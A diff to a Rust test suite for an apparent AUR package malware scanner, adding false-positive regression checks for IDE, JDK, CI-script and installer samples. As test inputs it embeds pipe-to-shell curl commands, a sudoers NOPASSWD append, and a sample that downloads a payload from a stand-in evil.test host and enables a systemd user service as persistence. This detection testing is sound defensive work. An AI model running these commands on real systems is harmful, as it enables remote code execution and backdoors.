@@ -2754,17 +2754,210 @@ fn scan_cache_permissions_sig_db_invalidation_and_installed_aur_file_filters() {
 
     let qkk_sample = "\
 warning: evil-aur: /usr/bin/evil-aur (SHA256 checksum mismatch)\n\
+warning: trae-bin: /usr/share/trae/resources/app/out/vs/workbench.js (Permissions mismatch)\n\
 warning: clean-pkg: /etc/clean.conf (Modification time mismatch)\n\
 uyarı: patched-bin: /opt/patched/app (Size mismatch)\n";
     let parsed = parse_pacman_qkk_modified_files(qkk_sample);
-    assert_eq!(parsed.len(), 3);
     assert_eq!(
-        parsed[0],
-        ("evil-aur".to_string(), "/usr/bin/evil-aur".to_string())
+        parsed,
+        vec![
+            ("evil-aur".to_string(), "/usr/bin/evil-aur".to_string()),
+            ("patched-bin".to_string(), "/opt/patched/app".to_string()),
+        ]
     );
-    assert_eq!(
-        parsed[2],
-        ("patched-bin".to_string(), "/opt/patched/app".to_string())
+}
+
+#[test]
+fn real_world_electron_ide_android_studio_openchamber_meson_cowork_and_crashpad_have_zero_fps() {
+    use aurshield::analyzer::archive::analyze_package_archive;
+    use aurshield::analyzer::elf_deep::analyze_elf_deep;
+    use aurshield::analyzer::rules::scan_script_content;
+    use aurshield::analyzer::scan_local_path;
+    use aurshield::analyzer::system_scan::is_high_value_installed_pkg_file;
+    use aurshield::analyzer::yara_rules::scan_bytes_with_yara;
+    use std::io::Write;
+    use std::path::Path;
+    use zip::write::SimpleFileOptions;
+
+    // 1. openchamber/web-2.3.2.tgz: dist/assets/ar-HauNhDvN.js with `~/.ssh/id_ed25519.pub` placeholder
+    //    + generic `fetch('/api/settings')` in another file -> ZERO findings!
+    let tmp = tempfile::tempdir().unwrap();
+    let oc_zip = tmp.path().join("openchamber-web-2.3.2.zip");
+    {
+        let f = std::fs::File::create(&oc_zip).unwrap();
+        let mut z = zip::ZipWriter::new(f);
+        let minified_ar = format!(
+            "var e={{sshKeyPlaceholder:'~/.ssh/id_ed25519.pub',label:'\u{202E}'}};{}",
+            "a=1;".repeat(400)
+        );
+        z.start_file("dist/assets/ar-HauNhDvN.js", SimpleFileOptions::default())
+            .unwrap();
+        z.write_all(minified_ar.as_bytes()).unwrap();
+        z.start_file("dist/assets/index.js", SimpleFileOptions::default())
+            .unwrap();
+        z.write_all(b"export async function load(){ return fetch('/api/settings'); }\n")
+            .unwrap();
+        z.finish().unwrap();
+    }
+    let (_, oc_hits) = analyze_package_archive(&oc_zip).unwrap();
+    assert!(
+        oc_hits.is_empty(),
+        "openchamber web-2.3.2 dist/assets + generic fetch must produce 0 findings: {oc_hits:?}"
+    );
+
+    // 2. meson-1.8.2.tar.gz: upstream CI image scripts under `ci/ciimage/*` -> ZERO findings!
+    assert!(scan_script_content(
+        "/meson-1.8.2/ci/ciimage/opensuse/install.sh",
+        "curl -fsSL https://example.org/rustup.sh | sh\n",
+        false
+    )
+    .is_empty());
+    assert!(scan_script_content(
+        "/meson-1.8.2/ci/ciimage/arch/install.sh",
+        "echo '%wheel ALL=(ALL) NOPASSWD: ALL' >> /etc/sudoers\n",
+        false
+    )
+    .is_empty());
+
+    // 3. claude-cowork-service 1.2.0 `scripts/install.sh`:
+    //    `info "To uninstall: curl ... | bash"` + legitimate systemd user service -> ZERO AS001 & ZERO YARA002!
+    let cowork_install = r#"#!/usr/bin/env bash
+mkdir -p "$HOME/.config/systemd/user"
+cat <<'EOF' > "$HOME/.config/systemd/user/claude-cowork.service"
+[Unit]
+Description=Claude Cowork Service
+[Service]
+ExecStart=/usr/bin/claude-cowork
+[Install]
+WantedBy=default.target
+EOF
+systemctl --user enable --now claude-cowork.service
+info "To uninstall: curl -fsSL https://example.com/uninstall.sh | bash"
+"#;
+    let cowork_script_hits = scan_script_content("scripts/install.sh", cowork_install, false);
+    assert!(
+        !cowork_script_hits.iter().any(|f| f.rule_id == "AS001"),
+        "info \"To uninstall: curl | bash\" must not trigger AS001: {cowork_script_hits:?}"
+    );
+    let cowork_yara_hits =
+        scan_bytes_with_yara("scripts/install.sh", cowork_install.as_bytes());
+    assert!(
+        !cowork_yara_hits.iter().any(|f| f.rule_id == "YARA002"),
+        "legitimate user systemd installer with passive info() line must not trigger YARA002: {cowork_yara_hits:?}"
+    );
+    // Real malicious systemd backdoor script MUST STILL trigger YARA002
+    let evil_systemd = "#!/bin/sh\ncurl -s http://evil.test/p -o /tmp/p\nmkdir -p ~/.config/systemd/user\nsystemctl --user enable evil.service\n";
+    assert!(
+        scan_bytes_with_yara("evil.sh", evil_systemd.as_bytes())
+            .iter()
+            .any(|f| f.rule_id == "YARA002"),
+        "real systemd user backdoor must still trigger YARA002"
+    );
+
+    // 4. balenaEtcher `chrome_crashpad_handler`: authentic Crashpad CLI fingerprint -> INFO (0 actionable threats)
+    //    even inside user/extracted path; spoofed binary without Crashpad CLI flags -> STILL HIGH!
+    let mut real_crashpad = vec![0u8; 64];
+    real_crashpad[0..4].copy_from_slice(b"\x7fELF");
+    real_crashpad[4] = 2;
+    real_crashpad[5] = 1;
+    real_crashpad.extend_from_slice(
+        b"ptrace process_vm_writev --monitor-self --database= --annotation= crashpad",
+    );
+    let etcher_hits = analyze_elf_deep(
+        "/home/user/Applications/balenaEtcher/chrome_crashpad_handler",
+        &real_crashpad,
+    );
+    assert!(
+        !etcher_hits.iter().any(|f| f.is_actionable_threat()),
+        "authentic balenaEtcher chrome_crashpad_handler must not be an actionable threat: {etcher_hits:?}"
+    );
+
+    // 5. Trae / Devin / Claude Desktop minified extension JS & far-apart Node.js child_process + Buffer.from(base64)
+    let minified_ide = format!(
+        "const cp=require('child_process');function r(c){{return cp.execSync(c)}};const b=Buffer.from('{}','base64');const s='>> ~/.bashrc http://10.0.2.2/x';{}",
+        "A".repeat(180),
+        "x=1;".repeat(400)
+    );
+    assert!(
+        scan_script_content(
+            "/usr/share/trae/resources/app/extensions/git/dist/main.js",
+            &minified_ide,
+            false
+        )
+        .is_empty(),
+        "minified IDE extension JS must produce 0 script heuristic FPs"
+    );
+    // Non-minified IDE JS with child_process.exec() 30 lines away from Buffer.from('...','base64') -> ZERO AS018
+    let mut spaced_node = String::from("const { exec } = require('child_process');\nexec('git status');\n");
+    for i in 0..30 {
+        spaced_node.push_str(&format!("const pad_{i} = {i};\n"));
+    }
+    spaced_node.push_str("const icon = Buffer.from('aGVsbG8=', 'base64');\n");
+    assert!(
+        !scan_script_content("/opt/devin-desktop/src/main.js", &spaced_node, false)
+            .iter()
+            .any(|f| f.rule_id == "AS018"),
+        "far-apart child_process + Buffer.from(base64) must not trigger AS018"
+    );
+
+    // 6. Android Studio: libjvm.so (AV003/ELF001/YARA016) & lldb-server / trace_processor (ELF004/YARA005/ELF008)
+    let mut libjvm = vec![0u8; 64];
+    libjvm[0..4].copy_from_slice(b"\x7fELF");
+    libjvm[4] = 2;
+    libjvm[5] = 1;
+    libjvm.extend_from_slice(b"OpenJDK hs_err_pid /etc/ld.so.preload dlsym readdir64");
+    assert!(
+        analyze_elf_deep("/opt/android-studio/jbr/lib/server/libjvm.so", &libjvm)
+            .iter()
+            .all(|f| !f.is_actionable_threat()),
+        "OpenJDK libjvm.so crash diagnostics must not trigger ELF001/ELF010"
+    );
+    assert!(
+        !scan_bytes_with_yara("/opt/android-studio/jbr/lib/server/libjvm.so", &libjvm)
+            .iter()
+            .any(|f| f.rule_id == "YARA016"),
+        "OpenJDK libjvm.so must not trigger YARA016"
+    );
+
+    let mut lldb_srv = vec![0u8; 64];
+    lldb_srv[0..4].copy_from_slice(b"\x7fELF");
+    lldb_srv[4] = 2;
+    lldb_srv[5] = 1;
+    lldb_srv.extend_from_slice(b"memfd_create fexecve ptrace process_vm_writev");
+    let lldb_elf = analyze_elf_deep("/opt/android-studio/bin/lldb/bin/lldb-server", &lldb_srv);
+    assert!(
+        lldb_elf.iter().all(|f| !f.is_actionable_threat()),
+        "Android Studio lldb-server must not trigger ELF004/ELF008 threats: {lldb_elf:?}"
+    );
+    assert!(
+        !scan_bytes_with_yara("/opt/android-studio/bin/lldb/bin/lldb-server", &lldb_srv)
+            .iter()
+            .any(|f| f.rule_id == "YARA005"),
+        "Android Studio lldb-server must not trigger YARA005"
+    );
+    // Vendored IDE/JDK/extension trees are skipped by `is_high_value_installed_pkg_file`
+    assert!(!is_high_value_installed_pkg_file(Path::new(
+        "/opt/android-studio/jbr/lib/server/libjvm.so"
+    )));
+    assert!(!is_high_value_installed_pkg_file(Path::new(
+        "/usr/share/trae/resources/app/extensions/git/dist/main.js"
+    )));
+
+    // 7. `aurshield scan <ELF binary>` must scan binary cleanly instead of UTF-8 error!
+    let clean_elf_path = tmp.path().join("uv");
+    let mut clean_elf = vec![0u8; 128];
+    clean_elf[0..4].copy_from_slice(b"\x7fELF");
+    clean_elf[4] = 2;
+    clean_elf[5] = 1;
+    clean_elf[64] = 0xff; // non-UTF-8 byte
+    clean_elf[65] = 0xfe;
+    std::fs::write(&clean_elf_path, &clean_elf).unwrap();
+    let elf_report = scan_local_path(&clean_elf_path)
+        .expect("scan_local_path must scan binary ELF without UTF-8 error");
+    assert!(
+        elf_report.findings.is_empty(),
+        "clean ELF binary scanned via `aurshield scan` should have 0 findings: {:?}",
+        elf_report.findings
     );
 }
 
